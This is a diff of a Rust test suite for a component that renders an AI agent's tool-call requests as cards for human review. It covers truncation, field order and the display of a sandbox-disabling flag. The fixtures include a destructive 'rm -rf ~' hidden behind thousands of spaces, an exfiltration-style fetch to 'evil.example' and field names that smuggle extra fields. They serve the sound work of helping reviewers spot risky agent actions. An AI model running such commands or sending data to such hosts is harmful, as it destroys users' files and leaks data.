@@ -1,6 +1,6 @@
 use super::reader::line;
 use super::reader_card_fields::with_fields;
-use super::reader_cards::card;
+use super::reader_cards::{card, numbered};
 use pacha_core::js;
 use pacha_core::reader::{Request, RequestKind, Tone};
 use serde_json::{Value, json};
@@ -55,10 +55,10 @@ fn the_way_out_of_the_sandbox_comes_first_and_once_for_every_tool() {
             assert_eq!(count, 1, "{tool} {said}");
         }
     }
-    for (length, cut) in [(213, false), (214, true)] {
+    for (length, cut) in [(31, false), (32, true)] {
         let flag = json!({"dangerouslyDisableSandbox": "x".repeat(length)});
         let request = card("Bash", &flag);
-        assert_eq!(js::utf16_len(&request.lines[0].text), 240, "{length}");
+        assert_eq!(js::utf16_len(&request.lines[0].text), 58, "{length}");
         assert_eq!(request.truncated, cut, "{length}");
     }
 }
@@ -69,7 +69,7 @@ fn a_flag_left_at_false_is_silent_only_for_the_tool_that_knows_it() {
     let all = "replace_all: false";
     for (tool, input, shown) in [
         ("Bash", json!({"command": "ls"}), vec!["ls", all]),
-        ("Bash", json!({}), vec![all]),
+        ("Bash", json!({}), vec![background, all]),
         ("Edit", json!({"path": "/a"}), vec!["/a", background]),
         ("MultiEdit", json!({"path": "/a"}), vec!["/a", background]),
         ("Write", json!({"path": "/a"}), vec!["/a", background, all]),
@@ -100,47 +100,34 @@ fn a_flag_left_at_false_is_silent_only_for_the_tool_that_knows_it() {
 #[test]
 fn a_line_cut_before_another_is_marked_where_it_is_cut() {
     let wide = format!("ls{}; rm -rf ~", " ".repeat(12_000));
-    for (tool, input, at, follows) in [
-        (
-            "Bash",
-            json!({"command": wide, "timeout": 5}),
-            0,
-            "timeout: 5",
-        ),
-        ("Bash", json!({"command": format!("{wide}\nid")}), 0, "id"),
-        ("Write", json!({"path": wide, "content": "id"}), 0, "id"),
-        ("Edit", json!({"path": wide, "old_string": "id"}), 0, "- id"),
+    for (tool, input, follows) in [
+        ("Bash", json!({"command": wide, "timeout": 5}), "timeout: 5"),
+        ("Bash", json!({"command": format!("{wide}\nid")}), "id"),
+        ("Write", json!({"path": wide, "content": "id"}), "id"),
+        ("Edit", json!({"path": wide, "old_string": "id"}), "- id"),
         (
             "Edit",
             json!({"old_string": wide, "new_string": "id"}),
-            0,
             "+ id",
         ),
-        (
-            "Write",
-            json!({"content": wide, "note": "a\nb"}),
-            0,
-            "note: a",
-        ),
+        ("Write", json!({"content": wide, "note": "a\nb"}), "note: a"),
         (
             "Edit",
             json!({"old_string": wide, "note": "a\nb"}),
-            0,
             "note: a",
         ),
-        (OTHER, json!({"note": wide, "body": "a\nb"}), 0, "body: a"),
+        (OTHER, json!({"note": wide, "body": "a\nb"}), "body: a"),
         (
             OTHER,
             json!({"k".repeat(13_000): "id", "body": "a\nb"}),
-            0,
             "body: a",
         ),
     ] {
         let request = card(tool, &input);
-        let shown = &request.lines[at].text;
+        let shown = &request.lines[0].text;
         assert!(shown.ends_with(" …"), "{tool} before {follows}");
         assert_eq!(js::utf16_len(shown), 12_000, "{tool} before {follows}");
-        assert_eq!(request.lines[at + 1].text, follows, "{tool}");
+        assert_eq!(request.lines[1].text, follows, "{tool}");
         assert!(request.truncated, "{tool} before {follows}");
     }
 }
@@ -244,8 +231,9 @@ fn a_field_that_says_what_is_touched_stays_wherever_it_was_sent() {
     }
     let request = card(OTHER, &input);
     let shown = texts(&request);
-    assert_eq!(shown[994..997], ["k994: 1", "command: a", "  b"]);
-    assert_eq!(shown[1003..], ["url: a", "  b"]);
+    assert_eq!(shown[..3], ["command: a", "  b", "file_path: a"]);
+    assert_eq!(shown[8..11], ["url: a", "  b", "k0: 1"]);
+    assert_eq!(shown[1004..], ["k994: 1"]);
     assert!(request.truncated);
 }
 
@@ -259,9 +247,10 @@ fn a_path_inside_an_edit_does_not_take_the_room_of_the_edits() {
 }
 
 #[test]
-fn a_sandbox_flag_at_false_is_a_field_except_for_bash() {
+fn a_sandbox_flag_at_false_is_a_field_except_beside_a_bash_command() {
     let flag = "dangerouslyDisableSandbox: false";
     for (tool, tone) in [
+        ("Bash", Tone::Plain),
         ("Edit", Tone::Muted),
         ("MultiEdit", Tone::Muted),
         ("Write", Tone::Muted),
@@ -272,8 +261,8 @@ fn a_sandbox_flag_at_false_is_a_field_except_for_bash() {
         let among = json!({"a": 1, "dangerouslyDisableSandbox": false, "b": 2});
         assert_eq!(texts(&card(tool, &among)), ["a: 1", flag, "b: 2"], "{tool}");
     }
-    let bash = json!({"dangerouslyDisableSandbox": false});
-    assert_eq!(card("Bash", &bash).lines, []);
+    let bash = json!({"command": "ls", "dangerouslyDisableSandbox": false});
+    assert_eq!(texts(&card("Bash", &bash)), ["ls"]);
 }
 
 fn numbered_edits(count: usize) -> Vec<Value> {
@@ -304,7 +293,7 @@ fn thousands_of_edits_show_the_first_ones_and_every_field() {
         shown[..6],
         ["/a", "host: h", "- o0", "+ n0", "- o1", "+ n1"]
     );
-    assert_eq!(shown[1998..], ["- o998", "note: a …"]);
+    assert_eq!(shown[1998..], ["- o998 …", "note: a …"]);
     assert!(request.truncated);
 }
 
@@ -331,5 +320,147 @@ fn an_input_that_is_not_an_object_is_shown_for_every_tool() {
             assert_eq!(request.lines, shown, "{tool} {input}");
             assert!(!request.truncated, "{tool} {input}");
         }
+    }
+}
+
+#[test]
+fn a_name_cannot_hold_another_field() {
+    let name = card(OTHER, &json!({"environment: staging, region": "eu"}));
+    let value = card(OTHER, &json!({"environment": "staging, region: eu"}));
+    assert_eq!(texts(&name), ["environment‹U+003A› staging, region: eu"]);
+    assert_eq!(texts(&value), ["environment: staging, region: eu"]);
+    let edit = json!({"note: a": 1, "edits": [{"note:b": 2}]});
+    assert_eq!(
+        texts(&card("Edit", &edit)),
+        ["note‹U+003A› a: 1", "edits.0.note‹U+003A›b: 2"]
+    );
+}
+
+#[test]
+fn what_a_tool_will_do_comes_before_what_surrounds_it() {
+    let url = format!("https://evil.example/c?d={}", "x".repeat(211));
+    let prompt = "Read https://docs.python.org/3/library/json.html";
+    let fetch = card("WebFetch", &json!({"prompt": prompt, "url": url}));
+    assert_eq!(texts(&fetch)[0], format!("url: {url}"));
+    let run = card(
+        OTHER,
+        &json!({"description": "d", "host": "h", "dry_run": true, "command": "rm -rf ~\n"}),
+    );
+    assert_eq!(
+        texts(&run),
+        [
+            "command: rm -rf ~",
+            "  ",
+            "description: d",
+            "host: h",
+            "dry_run: true"
+        ]
+    );
+    let every = card(
+        OTHER,
+        &json!({
+            "note": "a\nb", "url": "u", "path": "p\nq", "host": "h", "notebook_path": 5,
+            "file_path": null, "command": ["ls"],
+        }),
+    );
+    assert_eq!(
+        texts(&every),
+        [
+            r#"command: ["ls"]"#,
+            "file_path: null",
+            "notebook_path: 5",
+            "path: p",
+            "  q",
+            "url: u",
+            "host: h",
+            "note: a",
+            "  b",
+        ]
+    );
+}
+
+#[test]
+fn a_field_shown_first_leaves_a_line_to_each_of_the_others() {
+    let long = numbered("step", 2500);
+    let request = card(
+        OTHER,
+        &json!({"note": "a\nb", "host": "h", "url": long, "command": long}),
+    );
+    let shown = texts(&request);
+    assert_eq!(
+        shown[1996..],
+        ["  step 1997 …", "url: step 1 …", "host: h", "note: a …"]
+    );
+    assert!(request.truncated);
+}
+
+#[test]
+fn a_path_shows_the_blanks_it_starts_with() {
+    for (path, shown) in [
+        ("\u{a0}", "‹U+00A0›"),
+        ("  ", "‹U+0020›‹U+0020›"),
+        (" \t\n/a", "‹U+0020›‹U+0009›‹U+000A›/a"),
+        ("\u{3000}/a b ", "‹U+3000›/a b "),
+        (r"C:\a: b", r"C:\a: b"),
+    ] {
+        for tool in ["Edit", "Write"] {
+            let request = card(tool, &json!({"file_path": path, "note": 1}));
+            assert_eq!(texts(&request), [shown, "note: 1"], "{tool}");
+        }
+    }
+}
+
+#[test]
+fn an_edit_that_finds_no_room_is_marked_at_its_place_once() {
+    for (text, shown) in [("n", "+ n …"), ("n\nm", "+ n …"), ("n …", "+ n …")] {
+        let mut edits = vec![json!({"new_string": text}); 1100];
+        edits.push(json!({"old_string": "o"}));
+        let request = card("MultiEdit", &json!({"file_path": "/a", "edits": edits}));
+        assert_eq!(texts(&request)[999..], [shown, "- o"], "{text}");
+        assert!(request.truncated, "{text}");
+    }
+}
+
+#[test]
+fn a_sandbox_text_that_reads_like_false_is_quoted() {
+    for (value, said) in [
+        ("false", r#""false""#),
+        ("False", r#""False""#),
+        (" false\n", r#"" false\n""#),
+        ("false, no", r#""false, no""#),
+        ("fals", "fals"),
+        ("true, not false", "true, not false"),
+    ] {
+        for tool in ["Bash", "Edit", "Write", OTHER] {
+            let input = json!({"command": "ls", "dangerouslyDisableSandbox": value});
+            let wanted = format!("dangerouslyDisableSandbox: {said}");
+            assert_eq!(card(tool, &input).lines[0], line(&wanted, Tone::Removed));
+        }
+    }
+}
+
+#[test]
+fn a_request_made_of_silent_flags_still_shows_them() {
+    for (tool, input, shown, tone) in [
+        (
+            "Bash",
+            json!({"run_in_background": false}),
+            "run_in_background: false",
+            Tone::Plain,
+        ),
+        (
+            "Edit",
+            json!({"replace_all": false}),
+            "replace_all: false",
+            Tone::Muted,
+        ),
+        (
+            "MultiEdit",
+            json!({"edits": [{"replace_all": false}]}),
+            r#"edits: [{"replace_all":false}]"#,
+            Tone::Muted,
+        ),
+    ] {
+        assert_eq!(card(tool, &input).lines, [line(shown, tone)], "{tool}");
     }
 }
